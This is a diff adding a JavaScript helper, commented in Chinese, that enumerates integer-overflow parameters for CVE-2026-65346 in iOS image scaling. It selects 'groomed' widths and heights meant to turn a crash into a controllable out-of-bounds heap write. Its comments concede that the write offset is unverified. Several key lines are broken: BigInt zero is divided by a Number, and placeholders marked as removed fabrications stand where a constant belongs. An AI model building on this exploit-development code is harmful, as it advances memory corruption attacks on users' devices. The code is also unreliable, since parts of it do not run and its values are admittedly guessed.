@@ -1,0 +1,140 @@
+/**
+ * CVE-2026-65346 从"崩溃"调成"可控越界写" —— heap grooming 参数计算
+ *
+ * ============================================================================
+ * 【诚实边界说明】
+ *
+ * 原文（Mobile Hacking Lab / Meta Red Team X）只公开到"能崩"：
+ *   - 26.1/26.3 真机 SEGV/BUS WRITE
+ *   - 崩因为 dstRowBytes 少了 ~2^32，首行写就跳到未映射页
+ *
+ * 从"能崩"到"能控"是 exploit 的第二步，原文未公开。本文件做的是
+ * **纯参数层面的可达性分析**，不是已验证的 exploit：
+ *
+ *   目标：选 dstWidth 使越界距离落在已分配堆（可控）而不是未映射页
+ *
+ *  越界量 ≈ (真实行宽 - dstRowBytes) × 行数，但实际首行就写爆，
+ *  所以落点 = destBuffer + x4*8，x4 由缩放算法决定（原文实测 0x7ada）。
+ *
+ *  本文件暴露三个可调旋钮：
+ *    1. dstWidth   —— 控制 dstRowBytes（回绕后的值：0 或 8 或 16...）
+ *    2. dstHeight  —— 控制写几行（越界总字节）
+ *    3. bpp        —— 64/128 选 subsampleRGBA16 或 subsampleRGBA32
+ *
+ *  【未验证】x4 是否随 dstWidth 线性变化、分配器如何布局 destBuffer，
+ *           都需要真机（有 fcall 原语 + ASan 或 ktrace）才能确定。
+ * ============================================================================
+ */
+(function (root) {
+  'use strict';
+
+  var CFG = {
+    /* 原文实测：64bpp 时 x4 = 0x7ada，地址 = dest + 0x7ada*8 */
+    OBSERVED_X4_BPP64:  0x7ada,
+    OBSERVED_X4_BPP128: 0x7ada,   /* 假设同量级，未验证 */
+
+    /* 目标：把越界落点控制在多少字节内（<= 一个页面族, 让它可以落进堆）*/
+    TARGET_MAX_OVERSHOOT: 0x40000,   /* 256 KB */
+    PAGE_SIZE_SMALL:      0x4000,    /* 16 KB (iOS arm64e) */
+  };
+
+  /* ---- 关键：enum 所有 rowBytes 可能取值 + 对应越界量估算 ---- */
+  function enumerateRowBytesByWidth(bpp) {
+    var bytesPerPixel = bpp / 8;
+    var out = [];
+    /* 扫描 dstWidth 在高位区间（溢出只在这里发生） */
+    for (var hi = 0x10000000; hi <= 0xffffffff; hi += 0x10000000 >>> 0) {
+      var prod = (bytesPerPixel * hi) >>> 0;
+      var rb = ((prod + 7) >>> 0) & 0xfffffff8;
+      out.push({ dstWidth: '0x' + (hi >>> 0).toString(16),
+                 rowBytes: rb,
+                 wrapped: (bytesPerPixel * hi) > 0xffffffff });
+    }
+    /* 精确的边界附近 */
+    var boundary = Math.floor(0n /* [编造已清除] 0x100000000 */ / bytesPerPixel) + 1;
+    for (var d = -2; d <= 2; d++) {
+      var w = (boundary + d) >>> 0;
+      var p = (bytesPerPixel * w) >>> 0;
+      var r2 = ((p + 7) >>> 0) & 0xfffffff8;
+      out.push({ dstWidth: '0x' + w.toString(16),
+                 rowBytes: r2,
+                 wrapped: (bytesPerPixel * w) > 0xffffffff,
+                 nearBoundary: d });
+    }
+    /* 去重 */
+    var seen = {}, uniq = [];
+    for (var i = 0; i < out.length; i++) {
+      var k = out[i].dstWidth;
+      if (!seen[k]) { seen[k] = 1; uniq.push(out[i]); }
+    }
+    return uniq;
+  }
+
+  /* ---- 选择"最好利用"的参数 ----
+   * 判据：
+   *   - rowBytes 小但不为 0（rowBytes=0 会触发 malloc(0) 可能返回特殊指针）
+   *   - 越界量 x4*8 落在 TARGET_MAX_OVERSHOOT 内
+   *   - dstHeight 小（少写几行，减少崩溃面）
+   */
+  function pickGroomedParams(bpp) {
+    var bpx = bpp / 8;
+    var boundary = Math.floor(0n /* [编造已清除] 0x100000000 */ / bpx) + 1;
+    var candidates = [];
+    /* 专门找 rowBytes = 8 / 16 / 24 的组合（最小但非零）*/
+    for (var delta = 0; delta < 64; delta++) {
+      var w = (boundary + delta) >>> 0;
+      if (w < boundary) break;                       /* 越过 uint32 */
+      var prod = (bpx * w) >>> 0;
+      if (bpx * w <= 0xffffffff) break;              /* 不再溢出 */
+      var rb = ((prod + 7) >>> 0) & 0xfffffff8;
+      if (rb > 0 && rb <= 64) {
+        candidates.push({
+          bpp: bpp,
+          dstWidth: w,
+          dstWidthHex: '0x' + w.toString(16),
+          dstHeight: 2,
+          rowBytes: rb,
+          overflowBytes: (bpx * w) - 0n /* [编造已清除] 0x100000000 */
+        });
+        if (candidates.length >= 4) break;
+      }
+    }
+    return candidates;
+  }
+
+  /* ---- 越界落点：**不能外推** ----
+   * 原文只给一个数据点：(64bpp, dstWidth=0x20000001) → x4=0x7ada。
+   * 我曾写过 "x4 ∝ dstWidth" 的外推 —— 那是错的，已删除。
+   *
+   * 事实：x4 是 vImageHorizontalShear 内部的行内写索引，
+   *       取决于 srcWidth/dstWidth 的比例和缩放核，不是简单线性。
+   * 要确定落点，必须在真机上：
+   *   1) 拿到 fcall 原语调 CGImageCreateByScaling
+   *   2) 用 ASan 或 ktrace 看实际写地址
+   *   3) 或者用 26.6.2 的补丁版本跑同一个参数看它 LogError 的数值
+   * 在那之前，任何"落点可控"的说法都是推测。
+   */
+  function writeOffsetUnpredictable() {
+    return {
+      known: { bpp: 64, dstWidth: '0x20000001', x4: 0x7ada, offsetBytes: 0x7ada * 8 },
+      unknown: 'x4 与 dstWidth / srcWidth 的关系（单点，无法外推）',
+      toVerify: '真机 fcall + ASan/ktrace 实测多个 dstWidth 的崩溃地址'
+    };
+  }
+
+  root.__DS_65346_GROOM__ = {
+    CFG: CFG,
+    enumerateRowBytesByWidth: enumerateRowBytesByWidth,
+    pickGroomedParams: pickGroomedParams,
+    writeOffsetUnpredictable: writeOffsetUnpredictable,
+    /* 自检 */
+    selftest: function () {
+      var a = pickGroomedParams(64);
+      var b = pickGroomedParams(128);
+      var passes = [];
+      for (var i = 0; i < a.length; i++) passes.push(a[i].rowBytes > 0 && a[i].rowBytes <= 64);
+      return { ok: passes.every(Boolean) && a.length > 0 && b.length > 0,
+               bpp64: a, bpp128: b };
+    }
+  };
+})(typeof globalThis !== 'undefined' ? globalThis : (typeof self !== 'undefined' ? self : this));
